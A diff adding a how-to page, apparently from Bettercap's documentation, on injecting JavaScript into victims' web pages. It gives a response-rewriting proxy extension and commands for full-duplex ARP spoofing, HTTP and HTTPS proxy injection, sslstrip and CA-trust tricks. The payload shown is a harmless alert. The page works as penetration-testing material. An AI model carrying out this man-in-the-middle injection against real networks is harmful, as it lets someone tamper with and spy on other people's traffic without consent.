@@ -1,0 +1,184 @@
+---
+title: "How to Inject JavaScript into HTTP Pages"
+description: "Drive Bettercap http.proxy and https.proxy extensions to inject JavaScript into HTML pages, hook requests and responses, and verify the spoofed events."
+sidebar:
+  hidden: true
+howto:
+  category: network
+  kind: procedure
+  modules: [http.proxy, https.proxy, arp.spoof]
+  difficulty: intermediate
+  time: "20 min"
+  duration: PT20M
+  requirements:
+    - Bettercap 2.43.0 with root privileges for ARP spoofing and port redirection
+    - A target host on the same IPv4 subnet whose traffic passes through the Bettercap host
+    - An HTML page served over HTTP or HTTPS that contains a closing head tag
+  reference: Bettercap 2.43.0
+  order: 80
+  steps:
+    - name: Step 1 — Write a proxy extension
+      text: Create an ES5 JavaScript file that declares onLoad, onExit or onResponse and rewrites the response body before the closing head tag.
+    - name: Step 2 — Put the target in path with ARP spoofing
+      text: Set the ARP spoof target, enable full-duplex spoofing and start arp.spoof after the proxy is listening so HTTP traffic reaches the proxy.
+    - name: Step 3 — Start http.proxy with the extension or injectjs
+      text: Point http.proxy.script at the extension file or set http.proxy.injectjs to inline code or a file path, then start the proxy and confirm it is listening.
+    - name: Step 4 — Trigger a page and verify the response
+      text: Request the target page from the victim, confirm the injected script appears in the browser or response, and inspect the spoofed-response event in events.show.
+    - name: Step 5 — Inject into HTTPS with CA trust
+      text: Enable https.proxy with its extension and make the client trust the generated CA certificate, because TLS interception re-signs origin certificates on the fly.
+    - name: Step 6 — Stop the proxies and restore ARP
+      text: Turn off arp.spoof, http.proxy and https.proxy so the target regains its original ARP mapping and proxy redirection is removed.
+---
+
+Bettercap's `http.proxy` is a transparent HTTP proxy with a JavaScript extension runtime. It can inject a script into every HTML response using `http.proxy.injectjs`, or run a module script through `http.proxy.script` that hooks requests and responses. The companion `https.proxy` offers the same extension callbacks for TLS traffic, but requires the client to trust Bettercap's certificate authority.
+
+Injection works by rewriting the response body before it reaches the browser. A module can call `res.ReadBody()`, append a script tag before `</head>`, and assign the result back to `res.Body`. The interpreter is limited to ES5: no `for/of`, typed arrays or classes. You need an active man-in-the-middle position, normally full-duplex ARP spoofing against the target, or a rogue access point you control.
+
+:::note[Version scope]
+These parameters and callbacks match Bettercap 2.43.0. Newer builds add extra HTTPS certificate options that are not required for injection.
+:::
+
+## Step 1 — Write a proxy extension
+
+A proxy extension is a plain JavaScript file with at least one callback: `onLoad`, `onExit`, `onRequest`, `onResponse` or `onCommand`. The `onResponse` callback receives the request and response after the origin server replies. This sample reads the body, checks for `</head>` and replaces it with a script block.
+
+**JavaScript file**
+```js
+var injected = "alert('hello');";
+
+function onLoad() {
+  log_info("inject extension loaded");
+}
+
+function onResponse(req, res) {
+  if (res.ContentType.indexOf("text/html") == 0) {
+    var body = res.ReadBody();
+    if (body.indexOf("</head>") != -1) {
+      res.Body = body.replace(
+        "</head>",
+        '<script type="text/javascript">' + "\n" + injected + "</script>" + "</head>"
+      );
+    }
+  }
+}
+```
+
+Keep the extension ES5: use `var` and classic functions. Modules can also change request headers, override a response in `onRequest`, and call helpers such as `readFile`, `writeFile` and `log_info`. Save the file as `inject.js` in the directory where Bettercap runs, or use an absolute path.
+
+**Checkpoint:** the extension file exists and declares `onResponse` with ES5 syntax only.
+
+## Step 2 — Put the target in path with ARP spoofing
+
+The proxy only sees traffic that reaches the Bettercap host. On a switched network, ARP spoofing makes the target send its traffic through Bettercap. Full-duplex spoofing attacks both the target and the gateway so return traffic also passes through the host. Start the proxy before the spoofer so port redirection is in place first.
+
+**Bettercap session**
+```text
+set arp.spoof.targets 192.168.1.50
+set arp.spoof.fullduplex true
+http.proxy on
+arp.spoof on
+```
+
+Replace `192.168.1.50` with the victim address. `arp.spoof.targets` accepts MAC addresses, IP addresses, ranges and aliases. Keep the Bettercap host forwarding packets, since IP forwarding is enabled by default while spoofing. A rogue access point on Wi-Fi achieves the same in-path position without ARP.
+
+**Checkpoint:** `http.proxy on` reports that the proxy is running and `arp.spoof` starts without error.
+
+## Step 3 — Start http.proxy with the extension or injectjs
+
+You can use the extension file or the simpler `http.proxy.injectjs` parameter. `injectjs` accepts raw JavaScript code, a local file path or a URL. Use one mechanism per proxy; stop and restart the proxy when changing scripts.
+
+**Bettercap session**
+```text
+http.proxy off
+set http.proxy.script ./inject.js
+http.proxy on
+```
+
+Or inject a string directly:
+
+**Bettercap session**
+```text
+http.proxy off
+set http.proxy.injectjs "alert('hello')"
+http.proxy on
+```
+
+If a previous proxy is already running, run `http.proxy off` before changing parameters. The proxy listens on `http.proxy.port` (default `8080`) and redirects port `http.port` (default `80`) using iptables.
+
+**Checkpoint:** the log line for `http.proxy` shows it started with the configured script or injection string.
+
+## Step 4 — Trigger a page and verify the response
+
+Browse to an HTTP page from the target and watch the Bettercap session. A modified response emits `http.spoofed-response`; a modified request emits `http.spoofed-request`. You can also configure request and response dumping with `events.stream.http.request.dump` and `events.stream.http.response.dump`.
+
+**Bettercap session**
+```text
+events.show 20
+```
+
+On the client, open the page and use the browser's developer tools or view source. The injected `<script>` should appear immediately before `</head>`, and the alert or custom payload should execute. Pages without a literal `</head>` tag are skipped by this sample, and non-HTML content types are ignored by the `text/html` check.
+
+**Checkpoint:** the client page contains the injected script, and `events.show` lists an `http.spoofed-response` event when a response body is rewritten.
+
+## Step 5 — Inject into HTTPS with CA trust
+
+The HTTPS proxy uses the same extension API and the same `injectjs` concept, but TLS adds a trust boundary. Bettercap fetches the origin certificate and re-signs the chain on the fly with its own CA. The client must trust that CA, stored by default at `~/.bettercap-ca.cert.pem` with key `~/.bettercap-ca.key.pem`. Certificate pinning or strict validation failures will stop the page before injection runs.
+
+**Bettercap session**
+```text
+set https.proxy.script ./inject.js
+https.proxy on
+arp.spoof on
+```
+
+To use inline injection instead, set `https.proxy.injectjs` before `https.proxy on`. The HTTPS proxy can also strip HTTPS links when `https.proxy.sslstrip` is enabled, optionally alongside `http.proxy.sslstrip`. Verify with `events.show 20` for `https.spoofed-request` or `https.spoofed-response`, and confirm the certificate warning in the client browser.
+
+**Checkpoint:** the HTTPS page loads without a certificate error on the client, the injected script appears in the DOM, and an `https.spoofed-response` event is recorded.
+
+## Step 6 — Stop the proxies and restore ARP
+
+Stop the spoofer first, then the proxies, so the target stops sending traffic to the Bettercap host before redirection is removed. Turn off only the proxy you started.
+
+**Bettercap session**
+```text
+arp.spoof off
+http.proxy off
+https.proxy off
+```
+
+By default `arp.spoof.skip_restore` is `false`, so Bettercap restores the target's ARP cache when the spoofer stops.
+
+**Checkpoint:** the spoofer and proxies report stopped, and the target's requests reach the real gateway without proxy redirection.
+
+## Injection paths compared
+
+| Path | What is modified | Client requirement | Main failure point |
+| --- | --- | --- | --- |
+| `http.proxy.injectjs` | Every HTML page on plain HTTP | Traffic in path | Page lacks `</head>` or is not `text/html` |
+| `http.proxy.script` | Requests and responses via callbacks | Traffic in path | JS runtime rejects ES6 syntax |
+| `https.proxy.script` | HTML over TLS after MITM | Client trusts `~/.bettercap-ca.cert.pem` | Pinning, HSTS or untrusted CA |
+| `http.proxy.sslstrip` | Downgrades HTTPS links to HTTP | Plain HTTP link follows | HSTS or directly typed HTTPS URL |
+
+## Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| Extension loads but no page changes | Filter checks fail because content type is not `text/html` or body has no `</head>` | Log `res.ContentType` and `res.ReadBody()` with `log_info`, and adjust the marker |
+| Script error on load | ES6 syntax such as `let`, arrow functions or `for/of` | Rewrite using ES5 syntax only |
+| HTTP traffic not proxied | Target not in path or proxy started after spoofing failed | Confirm `arp.spoof on`, start the proxy first, and check forwarding |
+| HTTPS page shows certificate warning | Client does not trust the Bettercap CA | Install or trust `~/.bettercap-ca.cert.pem` on the client |
+| HTTPS page fails before injection | Certificate pinning, HSTS or malformed chain rejection | Use an HTTP target or a client and application that accept the CA |
+| No `http.spoofed-response` event | Response was not modified or response dump is disabled | Confirm `res.Body` changed and run `events.show 20` |
+
+## Related guides
+
+- [How to Sniff Passwords and Hashes on a Network](/how-to/network/sniff-passwords-and-hashes/)
+- [How to Host Payloads with a Built-In Web Server](/how-to/network/host-payloads-web-server/)
+- [All network how-tos](/how-to/network/)
+
+## Reference
+
+- [http.proxy reference](/modules/ethernet/proxies/httpproxy/)
+- [https.proxy reference](/modules/ethernet/proxies/httpsproxy/)
+- [Event stream events](/modules/core/eventsstream/)
